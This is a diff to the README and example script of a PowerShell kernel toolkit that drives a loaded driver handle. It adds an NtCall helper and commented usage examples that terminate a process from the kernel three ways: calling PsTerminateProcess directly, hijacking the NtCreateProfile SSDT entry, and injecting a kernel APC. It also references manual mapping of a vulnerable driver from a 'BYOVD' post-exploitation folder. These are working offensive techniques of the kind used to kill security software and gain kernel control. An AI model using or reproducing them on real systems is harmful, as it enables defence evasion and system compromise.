@@ -91,6 +91,7 @@ These helpers compose existing IOCTL wrappers (and, for `Map-KernelAddress -Kern
 - **SSDT hooking:** syscall redirection via SSDT entry patching with PTE remapping, stub validation, and crash recovery
 - **APC injection:** arbitrary kernel function execution in a target thread via KAPC
 - **Kernel Timers:** enumeration and cancellation of per-processor DPC timers with DeferredRoutine → module resolution
+- **Nt Call:** dynamic LdrGetDllHandle / LdrGetProcedureAddress or symbol RVA resolution with StdCall delegate invocation (Invoke-NtCall) and typed integer returns.
 
 ### Process, Token & Protection
 
@@ -162,6 +163,13 @@ These helpers compose existing IOCTL wrappers (and, for `Map-KernelAddress -Kern
 | `Resolve-KTimerDpcPtr` | (Internal) Decodes the XOR + rotate-encrypted DPC pointer stored in `KTIMER.Dpc` using `KiWaitAlways` / `KiWaitNever` global keys |
 | `Inspect-DpcTimerBlock` | (Internal) Reads a raw 512-byte `KDPC` + paired `KTIMER` block and returns parsed fields (`DeferredRoutine`, `DeferredContext`, `DueTime`, `Period`, sibling DPC at `+0x198`) |
 
+### Nt Call
+
+| Function | Description |
+|:--|:--|
+| `Set-IntPtr` | (Internal) Marshals typed scalar fields into an unmanaged memory buffer (`IntPtr`) for `UNICODE_STRING`, `ANSI_STRING`, `OBJECT_ATTRIBUTES`, and `CLIENT_ID` structs |
+| `Invoke-NtCall` | Dynamically resolves DLL exports via `LdrGetDllHandle` / `LdrGetProcedureAddress` (or symbol RVA fallback) and invokes them via `StdCall` delegates with typed integer returns |
+
 **Supported Signers:** `None` · `Authenticode` · `CodeGen` · `Antimalware` · `Lsa` · `Windows` · `WinTcb` · `WinSystem` · `App`
 
 **Offset table:**
@@ -220,18 +228,58 @@ try {
     
     # Job here
 
-    # Read Firmware tables
-    #Format-FirmwareTables -Handle $hFile
-
-    # Enum kernel timers
-    #Enum-KernelTimer -Handle $hFile | ? Module -NE 'No DPC' | Sort -Property Module -Descending | Format-Table -AutoSize
-        
-    # Enum Callbacks
-    #Enum-Callback -Handle $hFile -Type Process
-
-    # VA-PA Helpers
     $ntMod  = Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe'
     $ntBase = [Int64]$ntMod.ImageBase
+
+    # Terminate test Notepad process via PsTerminateProcess
+    <#
+    $psRva  = Resolve-SymbolRva -FunctionName PsTerminateProcess
+    $ntBase = (Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe').ImageBase
+    $proc   = Start-Process -FilePath Notepad -WindowStyle Normal -PassThru
+    $eProc  = (Get-ProcessEprocess -Handle $hFile -ProcessId $proc.Id).EprocessAddress
+    if ($ntBase -ne 0 -and $eProc -ne 0) {
+      $funcVA  = [Int64]$ntBase + [Int64]$psRva
+      $callRes = Invoke-KernelFunctionAtVa -Handle $hFile -FunctionVA $funcVA -Args @([Int64]$eProc, 0L)
+      Write-Host ("  [+] Call VA        : Ret 0x{0:X} | {1}" -f $callRes.ReturnValue, $callRes.Status.NTSTATUS)
+    }
+    #>
+
+    # Terminate test Notepad process via SsdtHook
+    <#
+    $ProcID = Start-Process -FilePath Notepad -WindowStyle Normal -PassThru |
+        Select-Object -ExpandProperty Id
+    $eProc = Get-ProcessEprocess -Handle $hFile -ProcessId $ProcID |
+        Select-Object -ExpandProperty EprocessAddress
+    $ctx = Set-SsdtHook -Handle $hFile `
+        -Hook "NtCreateProfile" `
+        -FuncName PsTerminateProcess `
+        -Resolve Symbol `
+        -Index 2
+    Invoke-NtCall `
+        -Dll ntdll.dll `
+        -Function NtCreateProfile `
+        -Values @($eProc, 0L) `
+        -Return Int64
+    Set-SsdtHook -Remove -Context $ctx
+    #>
+
+    # Execute arbitrary kernel function via APC injection
+    <#
+    $ProcID = Start-Process Notepad -PassThru | select -ExpandProperty Id
+    $FuncVA = $ntBase + [Int64](Resolve-SymbolRva -FunctionName 'PsTerminateProcess')
+    $eProc  = Get-ProcessEprocess -Handle $hFile -ProcessId $ProcID | select -ExpandProperty EprocessAddress
+    $Params = $([Int64]$eProc, 0L)
+    Inject-ThreadApc -Handle $hFile -ProcessId $ProcID -FunctionVA $FuncVA -Args $Params
+    #>
+
+    # Read Firmware tables
+    #Format-FirmwareTables -Handle $hFile
+    
+    # Enum kernel timers
+    #Enum-KernelTimer -Handle $hFile | ? Module -NE 'No DPC' | Sort -Property Module -Descending | Format-Table -AutoSize
+    
+    # Enum Callbacks
+    #Enum-Callback -Handle $hFile -Type Process
 
     # self-mapped PTE walk
     #Resolve-VaToPa -Handle $hFile -Va $ntBase #-Log
@@ -277,32 +325,6 @@ try {
 
     # Manual driver mapping (AdvCare)
     # Map-Driver -handle $hFile -DriverPath "D:\Software\MS Tools Pack\Post-Exploitation Tools\BYOVD\AdvCare.sys" -DriverName AdvCare -DeviceName AdvCare -DevicePrefix Device
-
-    # Terminate test Notepad process via PsTerminateProcess
-    # $psTerminate = Resolve-SymbolRva -FunctionName PsTerminateProcess
-    # $ntBase      = (Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe').ImageBase
-    # $proc        = Start-Process -FilePath Notepad -WindowStyle Normal -PassThru
-    # $eProc       = (Get-ProcessEprocess -Handle $hFile -ProcessId $proc.Id).EprocessAddress
-    # if ($ntBase -ne 0 -and $eProc -ne 0) {
-    #     $funcVA  = [Int64]$ntBase + [Int64]$psTerminate
-    #     $callRes = Invoke-KernelFunctionAtVa -Handle $hFile -FunctionVA $funcVA -Args @([Int64]$eProc, 0L)
-    #     Write-Host ("  [+] Call VA        : Ret 0x{0:X} | {1}" -f $callRes.ReturnValue, $callRes.Status.NTSTATUS)
-    # }
-
-    #$ProcID = Start-Process -FilePath Notepad -WindowStyle Normal -PassThru |
-    #    Select-Object -ExpandProperty Id
-    #$eProc = Get-ProcessEprocess -Handle $hFile -ProcessId $ProcID |
-    #    Select-Object -ExpandProperty EprocessAddress
-    #$ctx = Set-SsdtHook -Handle $hFile `
-    #    -Hook "NtCreateProfile" `
-    #    -FuncName PsTerminateProcess `
-    #    -Resolve Symbol `
-    #    -Index 2
-    #$res = Invoke-UnmanagedMethod -Dll ntdll.dll `
-    #    -Function NtCreateProfile `
-    #    -Values @($eProc, 0L) `
-    #    -Return int64
-    #Set-SsdtHook -Remove -Context $ctx
 }
 finally {
   Release-IntPtr $hFile -Method NtHandle
